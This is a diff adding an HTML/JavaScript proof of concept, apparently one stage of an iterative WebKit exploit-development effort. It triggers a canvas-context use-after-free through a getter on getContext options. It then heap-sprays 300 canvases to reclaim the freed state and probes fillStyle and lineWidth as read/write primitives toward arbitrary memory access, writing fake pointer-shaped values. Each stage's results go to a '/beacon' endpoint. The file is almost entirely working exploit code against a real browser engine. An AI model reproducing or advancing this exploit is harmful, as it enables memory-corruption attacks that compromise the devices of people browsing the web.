@@ -1,0 +1,140 @@
+<!--
+  p814v1 — arbitrary-address R/W attempt via the Canvas fillStyle string
+  channel (the p813-confirmed 4th channel), 14.23 guide shell.
+
+  Hypothesis (WebKit internals, Color struct):
+  - ContextState::m_fillStyle / m_strokeStyle hold a WTF::String or an
+    inline Color. Parsing '#RRGGBBAA' etc. runs through Color() ctor that
+    writes 32-bit ARGB into the state entry. The p813-S4 cross-reading
+    shows alias/stale share the SAME state backing, so a parsed color's
+    32 bits should be readable from the OTHER ctx's fillStyle.
+  - p814 test set:
+    T1: fillStyle color-parse bit-precision — set '#1A2B3C', read from
+        the other side: exact match? (string content channel vs
+        normalized-color channel)
+    T2: extended-form parses: color(srgb 0.1 0.2 0.3 / 0.5) /
+        rgba(255,0,0,0.5) — does the ALTERNATE parse path preserve the
+        bit pattern of the low 8 bits we want to control?  (alpha channel
+        rounding, premultiply, etc.)
+    T3: the WRITE-WIDTH test: can we control 32 arbitrary bits in the
+        state entry THROUGH the color parse? Compare TWO DIFFERENT
+        hex spellings that normalize to the same color — the difference
+        in readback bits accounts for the parser's canonicalization.
+    T4: if T1-T3 show exact 32-bit control: the state's fillStyle slot
+        is an arbitrary-32-bit WRITE channel and a matching READ channel.
+        Attempt the p691-style forge: write the color 32-bits such that
+        the raw bytes REINTERPRET as a pointer-pair half, then read
+        NEIGHBOUR slots (via cross-channel numeric props) for evidence
+        of a deref (p813 field map says prop offsets unchanged).
+    T5: attempt an arbitrary READ: set the 8-byte double 'lineWidth' to
+        a pointer-shaped value (Uint32-constructed via i2f()) through
+        the STALE ctx, then read alias.ctx props nearby — the shift
+        of the read value vs own-write = deref indicator.
+
+  Safe by default: no real address is dereferenced that isn't already
+  mapped (all candidate ptr values are WebProcess heap-shaped).
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p814v1 - fillStyle-bit-channel RW</title></head>
+<body><pre id="out">p814v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P814-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p814v1 start');
+
+var _b8=new ArrayBuffer(8),_f64=new Float64Array(_b8),_u32=new Uint32Array(_b8);
+function f2i(f){_f64[0]=f;return [_u32[1],_u32[0]];}
+function i2f(lo,hi){_u32[0]=lo>>>0;_u32[1]=hi>>>0;return _f64[0];}
+function f64hex(f){var p=f2i(f);var lo=('00000000'+p[1].toString(16)).slice(-8);var hi=('00000000'+p[0].toString(16)).slice(-8);return '0x'+hi+lo;}
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){
+    stale=c.getContext('2d');
+    return true;
+  }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  /* S1: repro p812 aliasing */
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* T1: hex-6 parsing bit-precision cross */
+  alias.fillStyle='#1A2B3C';
+  var s1='';try{s1=staleCtx.fillStyle;}catch(e){s1='ERR';}
+  bk('T1','6hex="'+s1+'"');
+  alias.fillStyle='#1A2B3CFF';
+  var s1b='';try{s1b=staleCtx.fillStyle;}catch(e){s1b='ERR';}
+  bk('T1b','8hex="'+s1b+'"');
+
+  /* T2: alternate parse paths — rgba() with fractional alpha, then bit-precision */
+  alias.fillStyle='rgba(255,0,0,0.5019607843137255)';   // alpha=128/255 exact
+  var s1c='';try{s1c=staleCtx.fillStyle;}catch(e){s1c='ERR';}
+  bk('T2','rgba-frac="'+s1c+'"');
+  alias.fillStyle='color(srgb 1 0 0 / 0.5)';
+  var s1d='';try{s1d=staleCtx.fillStyle;}catch(e){s1d='ERR';}
+  bk('T2b','color-srgb="'+s1d+'"');
+
+  /* T3: bit-pattern exactness test — two spellings, same color,
+     watch for WORD-level differences on the readback: */
+  alias.fillStyle='#101111';
+  var s1e='';try{s1e=staleCtx.fillStyle;}catch(e){s1e='ERR';}
+  alias.fillStyle='rgb(16,17,17)';
+  var s1f='';try{s1f=staleCtx.fillStyle;}catch(e){s1f='ERR';}
+  bk('T3','hex-spelling="'+s1e+'" rgb-spelling="'+s1f+'"');
+
+  /* T5: numeric-pointer-shape write via lineWidth — NOT a pointer deref,
+     only bit-pattern visibility (this is the raw state-entry 8 bytes). */
+  var vp1 = i2f(0x41541000, 0x00001000);  // fake ptr shape 0x0000100041541000
+  try{staleCtx.lineWidth = vp1;}catch(e){}
+  var vp1r;try{vp1r = alias.lineWidth;}catch(e){vp1r = -1;}
+  bk('T5','ptr-shape-write-then-read: '+f64hex(vp1r));
+
+  /* T4: the channel-width question, resolved by fingerprinting what
+     fillStyle returns when nothing set — does normalization round to
+     8 bits (exact) or emit floats? Also read fillStyle from BOTH
+     sides after each other, canvas-independent. */
+  try{staleCtx.fillStyle='#3E4F60';}catch(e){}
+  var sA='';try{sA=alias.fillStyle;}catch(e){sA='ERR';}
+  try{alias.fillStyle='#5F7081';}catch(e){}
+  var sB='';try{sB=staleCtx.fillStyle;}catch(e){sB='ERR';}
+  bk('T4','stale-then-read-alias="'+sA+'" alias-then-read-stale="'+sB+'"');
+
+  bk('DONE','p814 v1 complete — bit-channel map banked');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
